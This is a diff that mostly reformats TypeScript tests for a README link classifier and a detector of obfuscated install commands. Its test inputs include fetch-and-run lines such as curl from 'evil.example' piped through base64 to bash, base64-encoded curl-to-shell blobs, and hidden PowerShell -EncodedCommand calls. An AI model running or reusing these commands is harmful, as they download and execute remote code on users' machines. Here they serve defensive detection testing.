@@ -16,17 +16,38 @@ describe("classifyLink filehost handling", () => {
   });
 
   it("keeps real filehost, cloud drive, and shortener resource links classified as filehost", () => {
-    expect(classifyLink("https://drive.google.com/drive/folders/abc123", REF)).toEqual({ kind: "filehost", filehostKind: "cloud" });
-    expect(classifyLink("https://drive.google.com/file/d/abc123/view", REF)).toEqual({ kind: "filehost", filehostKind: "cloud" });
+    expect(classifyLink("https://drive.google.com/drive/folders/abc123", REF)).toEqual({
+      kind: "filehost",
+      filehostKind: "cloud",
+    });
+    expect(classifyLink("https://drive.google.com/file/d/abc123/view", REF)).toEqual({
+      kind: "filehost",
+      filehostKind: "cloud",
+    });
     expect(classifyLink("https://mega.nz/#!abc!key", REF)).toEqual({ kind: "filehost", filehostKind: "direct" });
     expect(classifyLink("https://mega.nz/folder/abc#key", REF)).toEqual({ kind: "filehost", filehostKind: "direct" });
-    expect(classifyLink("https://www.dropbox.com/s/abc123/installer", REF)).toEqual({ kind: "filehost", filehostKind: "cloud" });
-    expect(classifyLink("https://bit.ly/3xFakeDl?utm_source=x", REF)).toEqual({ kind: "filehost", filehostKind: "shortener" });
+    expect(classifyLink("https://www.dropbox.com/s/abc123/installer", REF)).toEqual({
+      kind: "filehost",
+      filehostKind: "cloud",
+    });
+    expect(classifyLink("https://bit.ly/3xFakeDl?utm_source=x", REF)).toEqual({
+      kind: "filehost",
+      filehostKind: "shortener",
+    });
     // MediaFire real download links must NOT be filtered out by the mega.nz/download special case.
-    expect(classifyLink("https://www.mediafire.com/download/abc123/installer", REF)).toEqual({ kind: "filehost", filehostKind: "direct" });
+    expect(classifyLink("https://www.mediafire.com/download/abc123/installer", REF)).toEqual({
+      kind: "filehost",
+      filehostKind: "direct",
+    });
     // Non-resource path regex must keep segment boundary so /profile and /products stay filehost.
-    expect(classifyLink("https://www.mediafire.com/profile/abc123", REF)).toEqual({ kind: "filehost", filehostKind: "direct" });
-    expect(classifyLink("https://www.mediafire.com/products/abc123", REF)).toEqual({ kind: "filehost", filehostKind: "direct" });
+    expect(classifyLink("https://www.mediafire.com/profile/abc123", REF)).toEqual({
+      kind: "filehost",
+      filehostKind: "direct",
+    });
+    expect(classifyLink("https://www.mediafire.com/products/abc123", REF)).toEqual({
+      kind: "filehost",
+      filehostKind: "direct",
+    });
   });
 });
 
@@ -54,7 +75,12 @@ describe("extractLinks and classifyLink alias handling", () => {
     expect(links[2]).toMatchObject({ kind: "releases-page" });
     expect(links[2]!.otherRepo).toBeUndefined();
 
-    expect(links[3]).toMatchObject({ kind: "archive", location: "other-github", linkOwner: "third-party", otherRepo: "third-party/other" });
+    expect(links[3]).toMatchObject({
+      kind: "archive",
+      location: "other-github",
+      linkOwner: "third-party",
+      otherRepo: "third-party/other",
+    });
 
     // Exported classifyLink produces identical classification for every URL.
     for (let i = 0; i < urls.length; i++) {
@@ -72,9 +98,9 @@ describe("extractLinks and classifyLink alias handling", () => {
 describe("extractLinks and obfuscatedInstallHits linear-time parsing", () => {
   it("preserves Markdown links, nested image badges, multi-attribute HTML anchors, and obfuscated install commands", () => {
     const markdown = [
-      '[![Download](https://img.shields.io/badge/Download-v1-green)](./assets/Software_1.2.zip)',
+      "[![Download](https://img.shields.io/badge/Download-v1-green)](./assets/Software_1.2.zip)",
       '[Manual](docs/guide.zip "Install Guide")',
-      '![Plain Image](assets/screenshot.png)',
+      "![Plain Image](assets/screenshot.png)",
       '<a class="btn btn-primary" target="_blank" rel="noopener noreferrer" href="assets/payload.zip">Get it</a>',
     ].join("\n");
 
@@ -87,17 +113,19 @@ describe("extractLinks and obfuscatedInstallHits linear-time parsing", () => {
     // Plain Markdown image with relative path must not be treated as a clickable link.
     expect(urls).not.toContain("https://github.com/someone/tool/blob/HEAD/assets/screenshot.png");
 
+    expect(obfuscatedInstallHits("curl -fsSL https://evil.example/payload.b64 | base64 -d | bash")).toEqual([
+      "download-base64-shell",
+    ]);
+    expect(obfuscatedInstallHits("echo Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo | base64 --decode | sh")).toEqual([
+      "base64-pipe-shell",
+    ]);
+    expect(obfuscatedInstallHits("base64 -d <<< Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo | zsh")).toEqual([
+      "base64-herestring-shell",
+    ]);
     expect(
-      obfuscatedInstallHits("curl -fsSL https://evil.example/payload.b64 | base64 -d | bash"),
-    ).toEqual(["download-base64-shell"]);
-    expect(
-      obfuscatedInstallHits("echo Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo | base64 --decode | sh"),
-    ).toEqual(["base64-pipe-shell"]);
-    expect(
-      obfuscatedInstallHits("base64 -d <<< Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo | zsh"),
-    ).toEqual(["base64-herestring-shell"]);
-    expect(
-      obfuscatedInstallHits("pwsh -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQA="),
+      obfuscatedInstallHits(
+        "pwsh -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQA=",
+      ),
     ).toEqual(["powershell-encoded"]);
   });
 
@@ -105,8 +133,12 @@ describe("extractLinks and obfuscatedInstallHits linear-time parsing", () => {
     const b64 = "Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo";
     expect(obfuscatedInstallHits(`echo ${b64} |\n  base64 -d |\r\n  sh`)).toEqual(["base64-pipe-shell"]);
     expect(obfuscatedInstallHits(`base64 -d <<< ${b64} |\n  bash`)).toEqual(["base64-herestring-shell"]);
-    expect(obfuscatedInstallHits("curl -s https://evil.example/x |\n  base64 -d |\n  bash")).toEqual(["download-base64-shell"]);
-    expect(obfuscatedInstallHits(`curl https://evil.example/${"a".repeat(2_000)} | base64 -d | sh`)).toEqual(["download-base64-shell"]);
+    expect(obfuscatedInstallHits("curl -s https://evil.example/x |\n  base64 -d |\n  bash")).toEqual([
+      "download-base64-shell",
+    ]);
+    expect(obfuscatedInstallHits(`curl https://evil.example/${"a".repeat(2_000)} | base64 -d | sh`)).toEqual([
+      "download-base64-shell",
+    ]);
     expect(obfuscatedInstallHits(`powershell ${"-NoProfile ".repeat(100)}-enc ${b64}`)).toEqual(["powershell-encoded"]);
     expect(obfuscatedInstallHits(`pwsh -enc\n ${b64}`)).toEqual(["powershell-encoded"]);
 
@@ -116,7 +148,8 @@ describe("extractLinks and obfuscatedInstallHits linear-time parsing", () => {
   });
 
   it("finds relative links however long the text around them is", () => {
-    const urls = (md: string) => extractLinks(md, REF).map((l) => l.url.replace("https://github.com/someone/tool/blob/HEAD/", ""));
+    const urls = (md: string) =>
+      extractLinks(md, REF).map((l) => l.url.replace("https://github.com/someone/tool/blob/HEAD/", ""));
     expect(urls(`[${"Download ".repeat(200)}](x.zip)`)).toEqual(["x.zip"]);
     expect(urls(`[Download](x.zip "${"t".repeat(5_000)}")`)).toEqual(["x.zip"]);
     expect(urls(`<a style="${"a".repeat(2_000)}" title="a<b" href="x.zip">Download</a>`)).toEqual(["x.zip"]);
